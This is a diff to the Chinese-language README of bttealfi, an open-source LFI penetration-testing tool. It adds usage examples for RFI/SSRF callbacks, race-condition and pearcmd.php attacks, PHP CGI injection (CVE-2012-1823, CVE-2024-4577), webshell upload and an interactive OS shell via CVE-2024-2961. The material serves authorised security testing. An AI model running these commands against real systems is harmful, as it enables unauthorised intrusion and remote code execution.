@@ -28,7 +28,7 @@ bttealfi 是一款開源滲透測試工具，可自動偵測並利用LFI漏洞�
 ```
 $ python bttealfi.py -h
 
-     / ┳┓┏┳┓     ┓ ┏┓┳  v3.0#beta.06
+     / ┳┓┏┳┓     ┓ ┏┓┳  v3.0#beta.07
     /  ┣┫ ┃ ╋┏┓┏┓┃ ┣ ┃
  . /   ┻┛ ┻ ┗┗ ┗┻┗┛┻ ┻  https://github.com/BTtea/BTteaLFI
 
@@ -39,7 +39,9 @@ optional arguments:
 
 Target:
   -u URL, --url URL     input URL
+  -r REQUESTFILE        Load HTTP request from a file (e.g. saved from Burp Suite)
   --data DATA           POST data
+  --force-ssl           Force usage of SSL/HTTPS for requests (useful with -r)
 
 General:
   --version             Show program's version number and exits
@@ -59,15 +61,27 @@ Testing:
   --prefix PREFIX       Specify prefix
   --suffix SUFFIX       Specify suffix
   --technique TECHNIQUE
-                        Specify testing techniques, Support RP, AP, and PHP_F options.
+                        Specify testing techniques: AP, RP, PHP_F, ST, WRAP, RFI, SSRF, RC, PEAR, CGI
   --php-wrapper PHP_WRAPPER
                         Default test keywords for 'php://filter'
-  --level {1,2,3}       File type detection level, the higher the level, the more file types can be detected. Default: 1
+  --level {1,2,3}       File type detection level. Default: 1
   --backend-app {all,php,aspx,jsp}
-                        Web backend technology (php, asp, jsp). Default: all.
+                        Web backend technology (php, aspx, jsp). Default: all.
+  --os-shell            Prompt for an interactive OS command shell via RCE
+  --web-root WEB_ROOT   Web document root path for webshell upload (e.g. /var/www/html).
+                        Auto-detected if omitted
+  --direct-pwn          Skip webshell upload and use direct command execution mode (CVE-2024-2961)
   --lfi-shell           Prompt for an interactive LFI shell
   --move Number         Number of path traversal levels, default is 5
   --path-depth Number   Traversal range for testing LFI path depth, default is 0
+  --st-range MAX-MIN    Suffix truncation test range (e.g. 4096-3900).
+                        Default: 4096-4000 for Linux, 256-100 for Windows
+  --phpinfo URL         URL of a phpinfo() page on the target for race
+                        condition attacks (e.g. http://target/info.php)
+  --callback-host HOST  Your IP/hostname reachable from the target for
+                        out-of-band RFI/SSRF detection (e.g. 192.168.1.100)
+  --callback-port PORT  Fixed port for the SSRF callback listener.
+                        Default: random port in 49152-65535
   --skip-xss            Skip XSS payload testing
   --test-skip Prompt    Skip payload tests for the specified prompt.
 
@@ -81,7 +95,10 @@ Detection:
 Output / Session:
   --batch               Never ask for user input, use the default behavior
   --answer ANSWER       Set predefined answers (e.g. "quit=N,follow=N")
-  --flush-session       Flush session files for current target
+  --flush-session       Flush all session files for current domain
+  --flush-current-session
+                        Flush the session file for the current URL path and parameters only
+  --fresh-queries       Run scan without loading or saving session data
 
 Miscellaneous:
   --os OS type          Specify the backend operating system
@@ -99,9 +116,17 @@ Miscellaneous:
 
     `python bttealfi.py -u "http://target/vuln.php" --data '{"page":"*"}' --batch`
 
-* 清除成功注入紀錄
+* 清除該域名下的所有 session 紀錄
 
   `python bttealfi.py -u "http://target/vuln.php?page=*" --batch --flush-session`
+
+* 僅清除當前 URL 路徑與參數的 session 紀錄
+
+  `python bttealfi.py -u "http://target/vuln.php?page=*" --batch --flush-current-session`
+
+* 僅測試不讀取也不儲存 session 資料（同 sqlmap 的 `--fresh-queries`）
+
+  `python bttealfi.py -u "http://target/vuln.php?page=*" --batch --fresh-queries`
 
 * 你可以加上 -v 參數來設定顯示的訊息詳細內容 [0-6]
 
@@ -138,6 +163,54 @@ Miscellaneous:
   如果不需要顯示內容，或者你可能只是要下載一些二進制文件，可以配合使用 --dump 參數來將輸入的檔案自動儲存至本地
 
   `python bttealfi.py -u "http://target/vuln.php?page=*" --batch -v 3 --lfi-shell --dump`
+
+* 載入 Burp Suite 匯出的 raw HTTP request 檔案
+
+  `python bttealfi.py -r request.txt --batch`
+
+  強制使用 HTTPS：
+
+  `python bttealfi.py -r request.txt --force-ssl --batch`
+
+* 指定測試技術
+
+  `python bttealfi.py -u "http://target/vuln.php?page=*" --technique RFI,SSRF --callback-host 192.168.1.100 --batch`
+
+* 自訂後綴截斷測試範圍
+
+  `python bttealfi.py -u "http://target/vuln.php?page=*" --technique ST --st-range 4096-3900 --batch`
+
+* 僅測試 PHP wrappers
+
+  `python bttealfi.py -u "http://target/vuln.php?page=*" --technique WRAP --batch`
+
+* 條件競爭攻擊（需要 phpinfo 頁面）
+
+  `python bttealfi.py -u "http://target/vuln.php?page=*" --phpinfo http://target/info.php --technique RC --batch`
+
+* 利用 pearcmd.php（需要 PHP Docker 且 register_argc_argv=On）
+
+  `python bttealfi.py -u "http://target/vuln.php?page=*" --technique PEAR --batch`
+
+  config-create 方式不需要外連；install 方式需要 `--callback-host`：
+
+  `python bttealfi.py -u "http://target/vuln.php?page=*" --technique PEAR --callback-host 192.168.1.100 --batch`
+
+* 測試 PHP CGI 參數注入（CVE-2012-1823 / CVE-2024-4577）
+
+  `python bttealfi.py -u "http://target/vuln.php?page=*" --technique CGI --batch`
+
+* 透過 RCE 取得互動式 OS 命令 shell
+
+  `python bttealfi.py -u "http://target/vuln.php?page=*" --os-shell --batch`
+
+  指定 webshell 上傳的網站根目錄路徑：
+
+  `python bttealfi.py -u "http://target/vuln.php?page=*" --os-shell --web-root /var/www/html --batch`
+
+* 跳過 webshell 上傳，直接使用命令執行模式（CVE-2024-2961）
+
+  `python bttealfi.py -u "http://target/vuln.php?page=*" --os-shell --direct-pwn --batch`
 
 # 一些演示截圖
 #### 使用除錯參數
